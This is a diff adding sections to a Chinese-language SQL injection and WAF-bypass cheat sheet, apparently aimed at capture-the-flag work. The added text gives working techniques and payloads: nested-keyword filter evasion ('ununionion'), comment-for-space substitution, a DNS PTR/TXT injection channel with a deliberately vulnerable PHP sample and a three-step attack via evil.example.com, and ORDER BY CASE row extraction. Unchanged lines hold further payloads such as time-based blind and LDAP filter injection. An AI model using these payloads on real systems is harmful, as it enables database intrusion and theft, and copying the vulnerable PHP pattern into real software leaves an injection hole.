@@ -100,6 +100,10 @@ if (preg_match('/^\d+＄/', $input)) { /* 放行 */ }
 
 **先测一遍**：同一关键字发两遍，看第二遍是否仍被拦——区分「删一次」和「循环删」。
 
+**嵌套的判定逻辑**：`ununionion` 能过，是因为过滤器把中间的 `union` 删掉后，两侧残骸 `un` + `ion` 拼回了 `union`。所以**嵌进去的那个词必须是完整关键字**，且删除后必须**恰好**还原。写成 `unionunion` 删掉一个还剩 `union`，说明过滤是循环的，换写法。
+
+**空格也被删时**：把空格写成 `/**/`，此时 `union/**/select` 里的 `union` 是独立的，过滤删掉它会留下 `/**/`，反而更安全 —— 所以**带注释分隔的关键字不做嵌套**，只有紧贴的关键字才做。
+
 ### 3.2 空格被过滤
 
 **判据**：空格被拦，但注释符/控制字符没拦。
@@ -321,7 +325,27 @@ password = */ OR 1=1 --
 | XMP | 同上，且常被应用主动解析 | `exiftool -XMP-dc:Description="' UNION SELECT 1,2,3--" a.jpg` |
 | 二维码 | 解码结果被信任为「安全输入」 | 生成含 payload 的 QR，空格用 `\t` 代替 |
 | HTTP 头 | 被写入日志表/虚拟主机解析 | `Host:`、`X-Forwarded-For:`、`User-Agent:`、`Referer:` |
+| DNS 记录 | 应用先反解 IP/查 TXT 再入库 | 见下「DNS 记录当注入通道」 |
 | LDAP 过滤器 | 前缀布尔树，`)(` 可重平衡 | `*))(|(uid=*` |
+
+**DNS 记录当注入通道**：应用对客户端 IP 做反解（`gethostbyaddr`、`dns_get_record`、`socket.gethostbyaddr`），把结果写进 SQL 时，**攻击者控制的 PTR/TXT 就是 payload 载体**。
+
+```php
+$host = gethostbyaddr($_SERVER['REMOTE_ADDR']);      // 反解攻击者 IP
+$rec  = dns_get_record($host);                        // 取该域名的 TXT
+mysql_query("UPDATE users SET resetinfo='$rec' WHERE ...");
+```
+
+打法三步：
+
+```text
+1. 给自己 IP 的 PTR 指向可控域名（evil.example.com）
+2. 在该域名上挂 TXT 记录，内容就是 SQL payload
+   TXT:  ' UNION SELECT flag FROM flags-- 
+3. 触发应用解析（注册、找回密码、登录日志都常调）
+```
+
+**判据**：源码里出现「反解 IP 或查 DNS 记录」的调用，且返回值进了 SQL 拼接。**任何「先反解再入库」的审计/风控/日志模块都查一遍** —— WAF 看不到 DNS 应答，这是它唯一的盲区。
 
 **XML 实体编码表**：
 
@@ -347,6 +371,14 @@ POST /cp/tbl_sort[0][]=(select if(substr(user_password,1,1)='a',sleep(5),0) from
 ```
 
 **要点**：`ORDER BY` 子查询极少被 WAF 覆盖（WAF 盯 `SELECT`/`UNION`），是绕 WAF 的好位置。方向参数同样可注入。
+
+**`WHERE` 完全不可用时**：只有排序参数能进 `ORDER BY`，用 `CASE` 把判断塞进排序键，让目标行浮到第一：
+
+```sql
+SELECT * FROM messages ORDER BY (CASE WHEN msg LIKE '%flag%' THEN 1 ELSE 0 END) DESC
+```
+
+配 `LIMIT 1` 精确取那一行。**判据**：能控制排序但控制不了筛选条件 → 用「条件表达式当排序键」把布尔结果变成可见的行序差。
 
 ## 12. SQLi → 其他漏洞的链
 
